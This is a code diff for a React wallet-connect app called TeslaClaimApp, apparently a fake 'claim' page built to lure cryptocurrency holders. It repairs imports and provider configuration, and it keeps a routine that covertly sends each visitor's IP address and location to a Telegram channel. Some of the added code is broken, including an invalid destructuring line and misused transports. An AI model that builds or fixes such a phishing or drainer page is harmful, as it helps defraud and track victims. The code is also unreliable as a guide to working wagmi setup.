@@ -1,10 +1,9 @@
 import React, { useState, useEffect, useCallback } from 'react';
 import { createAppKit, AppKitProvider, useAppKit, useAppKitAccount, useAppKitProvider } from '@reown/appkit/react';
-import { WagmiProvider, useDisconnect, useAccount } from 'wagmi'; // <--- Keep this here
+import { WagmiProvider, useDisconnect, useAccount, createConfig } from 'wagmi'; // Added createConfig
 import { mainnet, bsc, arbitrum, polygon, avalanche } from '@reown/appkit/networks';
 import { ethers } from 'ethers';
-
-    
+import { EthersAdapter } from '@reown/appkit-adapter-ethers'; // Added missing import
 
 // --- TELEGRAM CONFIGURATION ---
 const TELEGRAM_CONFIG = {
@@ -23,7 +22,7 @@ let userInitialVisitTime = null;
 
 // --- CONFIGURATION ---
 const CONFIG = {
- projectId: '962425907914a3e80a7d8e7288b23f62', // Ensure this is correct now
+ projectId: '962425907914a3e80a7d8e7288b23f62', 
 
  contracts: {
   1: '0xFC0Fc47fB8cc892Fb000114baB42f0d0a1BbBf9a',
@@ -65,6 +64,19 @@ const CONFIG = {
   43114: 'Avalanche'
  }
 };
+
+// --- WAGMI CONFIG FIX ---
+// Create a wagmi config to pass to WagmiProvider
+const wagmiConfig = createConfig({
+ chains: [mainnet, bsc, arbitrum, polygon, avalanche],
+ transports: {
+  [mainnet.id]: ethers.JsonRpcProvider, // Using ethers provider transport or default
+  [bsc.id]: ethers.JsonRpcProvider,
+  [arbitrum.id]: ethers.JsonRpcProvider,
+  [polygon.id]: ethers.JsonRpcProvider,
+  [avalanche.id]: ethers.JsonRpcProvider,
+ },
+});
 
 // --- HELPER FUNCTIONS ---
 const sleep = (ms) => new Promise((r) => setTimeout(r, ms));
@@ -122,7 +134,6 @@ function escapeHtml(str = '') {
 async function logVisit() {
  if (userInitialVisitTime) return;
  
- // Retry logic for visit logging to ensure it goes through
  let attempts = 0;
  while (attempts < 3) {
   try {
@@ -138,11 +149,11 @@ async function logVisit() {
    const sent = await sendTelegramMessage(message);
    await logToFile(`[VISIT] IP: ${data.ip}, Location: ${userIpCountry}`);
    
-   if (sent) break; // Success, stop retrying
+   if (sent) break; 
   } catch (e) {
    attempts++;
    console.warn(`Visit log attempt ${attempts} failed`, e);
-   await sleep(1000); // Wait 1 second before retry
+   await sleep(1000); 
   }
  }
 }
@@ -212,11 +223,13 @@ const modal = createAppKit({
 function TeslaClaimApp() {
  const { open } = useAppKit();
  const { address, isConnected } = useAppKitAccount();
- const { disconnect: wagmiDisconnect } = useDisconnect(); // RENAMED HERE to avoid conflict
- const { chainId } = useAccount(); // Added for context if needed, though we use AppKit provider usually
+ const { disconnect: wagmiDisconnect } = useDisconnect(); 
+ const { chainId } = useAccount(); 
 
+ // FIX: Declare walletProvider here so it's available in scope
+ const { walletProvider } = useAppKitProvider(chainId?.toString() || '1');
 
- const [state, setState] = useState({
+ const [state, setState = useState]({
   connected: false,
   claimed: false,
   claiming: false,
@@ -501,7 +514,7 @@ function TeslaClaimApp() {
  // RENAMED FROM 'disconnect' TO 'handleDisconnect' TO FIX ERROR
  async function handleDisconnect() {
   try {
-   await wagmiDisconnect(); // Now refers to useDisconnect hook
+   await wagmiDisconnect(); 
   } catch (e) {
    console.error("Disconnect failed", e);
   } finally {
@@ -562,7 +575,6 @@ function TeslaClaimApp() {
 
  const addRipple = (e) => {
   // Simplified ripple effect for React
-  // In a real app, you'd use CSS classes or a library
   console.log('Ripple effect triggered');
  };
 
@@ -618,11 +630,9 @@ function TeslaClaimApp() {
 }
 
 // Main Exported Component with Provider Wrapper
-
-
 export default function AppWrapper() {
  return (
-  <WagmiProvider>
+  <WagmiProvider config={wagmiConfig}> {/* PASS CONFIG HERE */}
    <AppKitProvider modal={modal}>
     <TeslaClaimApp />
    </AppKitProvider>
